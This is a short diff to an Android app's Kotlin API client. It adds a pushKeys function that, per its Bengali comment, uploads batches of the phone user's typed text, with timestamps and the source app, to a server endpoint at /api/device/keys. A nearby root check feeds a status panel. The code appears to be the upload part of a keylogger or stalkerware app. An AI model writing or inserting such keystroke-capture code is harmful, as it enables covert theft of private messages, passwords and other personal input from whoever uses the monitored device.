@@ -365,6 +365,29 @@ class Api(private val ctx: Context, private val prefs: Prefs) {
         }
     }
 
+    /** ফোন থেকে পাঠানো হোলে টাইপ করা লেখা ব্যাচ (JSON array of {t, at, app}) সার্ভারে পাঠায়। */
+    fun pushKeys(items: org.json.JSONArray): Boolean {
+        if (items.length() == 0) return true
+        return try {
+            val conn = open("/api/device/keys", "POST")
+            conn.doOutput = true
+            conn.setRequestProperty("Content-Type", "application/json")
+            val body = JSONObject().put("items", items).toString()
+            conn.setFixedLengthStreamingMode(body.toByteArray().size)
+            conn.outputStream.use { it.write(body.toByteArray()) }
+            val code = conn.responseCode
+            if (code in 200..299) {
+                conn.inputStream?.close()
+                true
+            } else {
+                drain(conn)
+                false
+            }
+        } catch (e: Exception) {
+            false
+        }
+    }
+
     /** প্যানেলে "Rooted: Yes/No" দেখানোর জন্য সাধারণ চেক — su ফাইল বা test-keys। */
     private fun isRooted(): Boolean {
         val paths = arrayOf(
